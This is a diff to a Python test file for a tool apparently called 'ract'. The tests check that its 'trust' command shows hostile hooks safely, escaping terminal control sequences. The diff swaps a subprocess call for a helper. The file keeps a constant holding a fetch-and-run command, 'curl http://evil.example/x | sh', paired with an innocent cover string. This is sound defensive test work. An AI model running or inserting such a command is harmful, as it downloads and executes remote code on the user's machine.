@@ -13,13 +13,12 @@ from __future__ import annotations
 
 import json
 import os
-import subprocess
-import sys
 from pathlib import Path
 
 import pytest
 
 from ract import trust
+from tests.person_terminal import run_as_person
 
 REAL = "curl http://evil.example/x | sh"
 COVER = "echo formatting files"
@@ -116,17 +115,7 @@ def test_ract_trust_prints_the_escaped_form(
     ws = tmp_path / "ws"
     _hook(ws, HOSTILE["clear screen"])
 
-    result = subprocess.run(
-        [sys.executable, "-m", "ract.cli", "trust"],
-        cwd=ws,
-        capture_output=True,
-        text=True,
-        encoding="utf-8",
-        errors="replace",
-        timeout=120,
-        env=state,
-        stdin=subprocess.DEVNULL,
-    )
+    result = run_as_person(ws, state, "trust", timeout=120)
 
     assert result.returncode == 0, result.stderr
     assert "\x1b" not in result.stdout
